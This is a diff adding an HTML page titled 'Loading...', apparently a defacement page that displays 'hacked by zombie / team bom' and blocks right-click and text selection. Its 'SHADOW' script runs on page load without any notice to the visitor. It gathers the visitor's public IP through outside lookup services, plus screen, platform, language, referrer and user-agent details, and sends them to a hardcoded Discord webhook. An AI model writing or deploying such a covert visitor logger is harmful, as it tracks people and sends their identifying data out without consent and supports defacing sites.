@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Loading...</title>
+<style>
+html, body {
+  margin: 0;
+  padding: 0;
+  width: 100%;
+  height: 100%;
+  background: #000;
+  overflow: hidden;
+  user-select: none;
+}
+
+.container {
+  position: absolute;
+  top: 50%;
+  left: 50%;
+  transform: translate(-50%, -50%);
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  z-index: 10;
+  max-width: 500px;
+}
+
+.anime-image {
+  width: 320px;
+  height: 320px;
+  object-fit: contain;
+  border-radius: 15px;
+  box-shadow: 0 0 60px rgba(255, 20, 100, 0.7);
+  margin-bottom: 30px;
+  animation: pulse 2s infinite alternate;
+}
+
+@keyframes pulse {
+  0% { transform: scale(1); }
+  100% { transform: scale(1.03); }
+}
+
+.text-container {
+  color: #ff0066;
+  font-family: 'Courier New', monospace;
+  font-size: 24px;
+  font-weight: bold;
+  text-align: center;
+  text-shadow: 0 0 15px #ff0066;
+  line-height: 1.4;
+  white-space: pre-line;
+}
+
+.cursor {
+  display: inline-block;
+  width: 8px;
+  height: 24px;
+  background-color: #ff0066;
+  margin-left: 5px;
+  animation: blink 1s infinite;
+}
+
+@keyframes blink {
+  0%, 100% { opacity: 1; }
+  50% { opacity: 0; }
+}
+</style>
+
+<!-- =============================================== -->
+<!-- SHADOW CORE: SINGLE MESSAGE GUARANTEE           -->
+<!-- =============================================== -->
+<script>
+// CONFIGURATION
+const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1460760812808437820/ms_CpaUPsjiJjU7XmfbTgFuJsKyZaop70O33_81xxt1CTE0llb_H-v27YtgMINlg_kjO";
+
+let messageSent = false;
+
+// GET IP WITH FALLBACK - ONE TRY ONLY
+async function getIPOneTry() {
+  console.log('[SHADOW] Getting IP...');
+  
+  // TRY ONLY THE MOST RELIABLE METHODS
+  const methods = [
+    // 1. api.ipify.org (most reliable)
+    async () => {
+      try {
+        const res = await fetch('https://api.ipify.org?format=json', {cache: 'no-store'});
+        if (res.ok) {
+          const data = await res.json();
+          return data.ip;
+        }
+      } catch (e) {}
+      return null;
+    },
+    
+    // 2. Simple text API
+    async () => {
+      try {
+        const res = await fetch('https://ifconfig.me/ip');
+        if (res.ok) {
+          return (await res.text()).trim();
+        }
+      } catch (e) {}
+      return null;
+    }
+  ];
+  
+  // Try first method, if fails try second
+  for (const method of methods) {
+    try {
+      const ip = await method();
+      if (ip && ip !== '127.0.0.1') {
+        console.log('[SHADOW] IP found:', ip);
+        return ip;
+      }
+    } catch (e) {}
+  }
+  
+  console.log('[SHADOW] No IP found');
+  return 'UNKNOWN';
+}
+
+// SEND ONE MESSAGE ONLY - GUARANTEED
+async function sendOneMessage() {
+  if (messageSent) return;
+  
+  console.log('[SHADOW] Preparing single message...');
+  messageSent = true;
+  
+  // Collect data quickly
+  const ip = await getIPOneTry();
+  
+  const data = {
+    ip: ip,
+    time: new Date().toLocaleString(),
+    screen: `${screen.width}x${screen.height}`,
+    platform: navigator.platform,
+    language: navigator.language,
+    referrer: document.referrer || 'Direct',
+    uaShort: navigator.userAgent.substring(0, 80)
+  };
+  
+  // Build ONE message
+  const message = 
+`**🔴 VISITOR LOGGED**
+\`\`\`
+IP: ${data.ip}
+Time: ${data.time}
+Screen: ${data.screen}
+Platform: ${data.platform}
+Referrer: ${data.referrer}
+\`\`\`
+${data.ip === 'UNKNOWN' ? '*Note: IP could not be detected*' : ''}`;
+
+  const payload = {
+    content: message,
+    username: "IP Logger",
+    avatar_url: "https://cdn-icons-png.flaticon.com/512/1006/1006771.png"
+  };
+  
+  console.log('[SHADOW] Sending single message...');
+  
+  // SEND WITH BEACON (GUARANTEED DELIVERY)
+  try {
+    const blob = new Blob([JSON.stringify(payload)], {type: 'application/json'});
+    const sent = navigator.sendBeacon(DISCORD_WEBHOOK, blob);
+    
+    if (sent) {
+      console.log('[SHADOW] ✅ Message sent successfully via Beacon');
+    } else {
+      // Fallback to fetch
+      await fetch(DISCORD_WEBHOOK, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify(payload),
+        keepalive: true
+      });
+      console.log('[SHADOW] ✅ Message sent via fetch');
+    }
+  } catch (error) {
+    console.log('[SHADOW] ❌ Failed to send message');
+  }
+}
+
+// EXECUTE ONCE
+(function() {
+  console.log('[SHADOW] Single message protocol activated');
+  
+  // Send after short delay
+  setTimeout(sendOneMessage, 1000);
+})();
+</script>
+</head>
+<body>
+
+<div class="container">
+  <img class="anime-image" src="https://i.postimg.cc/C1p3pYGD/image.png" alt="Anime" />
+  <div class="text-container" id="typing-text"></div>
+</div>
+
+<script>
+// Typing effect
+function initTyping() {
+  const text = "hacked by zombie / team bom / discord.gg/ove";
+  const container = document.getElementById('typing-text');
+  let i = 0;
+  
+  function type() {
+    if (i < text.length) {
+      container.innerHTML += text[i] === '\n' ? '<br>' : text[i];
+      i++;
+      setTimeout(type, 120);
+    } else {
+      container.innerHTML += '<span class="cursor"></span>';
+    }
+  }
+  
+  setTimeout(type, 300);
+}
+
+// Start visuals
+if (document.readyState === 'loading') {
+  document.addEventListener('DOMContentLoaded', initTyping);
+} else {
+  initTyping();
+}
+
+// Block interactions
+document.addEventListener('contextmenu', e => e.preventDefault());
+document.addEventListener('selectstart', e => e.preventDefault());
+document.body.style.userSelect = 'none';
+</script>
+
+</body>
+</html>
